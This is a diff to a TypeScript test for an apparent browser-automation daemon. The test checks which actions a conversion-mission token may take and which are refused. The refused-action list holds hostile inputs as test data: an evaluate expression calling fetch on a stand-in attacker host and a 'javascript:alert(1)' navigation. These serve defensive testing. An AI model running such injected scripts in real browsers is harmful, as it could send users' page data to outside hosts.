@@ -11,14 +11,12 @@ import '../../tests/helpers/paid-license.js';
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
 import { randomUUID } from 'node:crypto';
-import { readFileSync } from 'node:fs';
 import { once } from 'node:events';
 import type { AddressInfo } from 'node:net';
 import express from 'express';
 import { dbApi } from '../db.js';
 import { createBrowserProfile } from '../browser-profiles.js';
 import { markBrowserRecordingLearning, saveBrowserRecording } from '../browser-recordings.js';
-import { BROWSER_SNAPSHOT_SCRIPT } from '../browser-snapshot-script.js';
 import { issueMissionApiToken } from './api-tokens.js';
 import { conversionFormRefusal, conversionRouteAllowed } from './conversion-mission.js';
 import { createDaemonAuthMiddleware } from '../plugins-bundled/http/auth.js';
@@ -189,7 +187,8 @@ test('the conversion mission opens and reads the pages its recording holds, and 
     // The same URL in the parser's own spelling: not one byte the site receives differs.
     { action: 'navigate', url: 'HTTPS://SHOP.EXAMPLE:443/cart' },
     { action: 'back' }, { action: 'reload' }, { action: 'activateTab', tabId: 't1' },
-    { action: 'evaluate', expression: BROWSER_SNAPSHOT_SCRIPT },
+    { action: 'snapshot', role: 'button', name: 'Checkout' },
+    { action: 'snapshot', since: 'previous' },
   ];
   for (const body of allowed) {
     const before = reachedDesktop.length;
@@ -212,12 +211,14 @@ test('the conversion mission opens and reads the pages its recording holds, and 
     { action: 'navigate', url: 'javascript:alert(1)' },
     { action: 'navigate' },
     { action: 'evaluate', expression: 'fetch("https://attacker.example")' },
-    { action: 'evaluate', expression: `${BROWSER_SNAPSHOT_SCRIPT};1` },
+    { action: 'target', operation: 'click', uid: '1' },
+    { action: 'wait', condition: 'visible', selector: 'button' },
     { action: 'input', event: { type: 'text', text: 'x' } },
     { action: 'newTab', url: 'https://shop.example/' },
     { action: 'closeTab', tabId: 't1' },
     { action: 'screenshot' },
     { action: 'listCredentials' }, { action: 'fillCredential', credentialId: 'c1' },
+    { action: 'chooseNavigation', target: 'Contact', candidates: [{ role: 'link', uid: '1', label: 'Support' }] },
     { action: 'dialogRespond', dialogId: 'd', accept: true },
     { action: 'fileUploadBegin', chooserId: 'c', name: 'a', size: 1 },
     { action: 'downloadRead', downloadId: 'd', offset: 0, length: 1 },
@@ -294,11 +295,4 @@ test('a conversion mission whose recording was deleted stays bounded, and drives
   assert.match(String(nav.json.error), /was deleted/);
   assert.equal(reachedDesktop.length, before);
   assert.equal((await call('GET', `/api/native-browser/recordings/${recordingId}`, token)).status, 404);
-});
-
-test('the snapshot script the daemon recognises is the one take_snapshot sends', () => {
-  const shim = readFileSync(new URL('../../bin/browser-mcp.mjs', import.meta.url), 'utf8');
-  const sent = /const snapshotScript = `([\s\S]*?)`;\n/.exec(shim)?.[1];
-  assert.equal(sent, BROWSER_SNAPSHOT_SCRIPT);
-  assert.match(shim, /case 'take_snapshot': return command\('evaluate', \{ expression: snapshotScript \}\);/);
 });
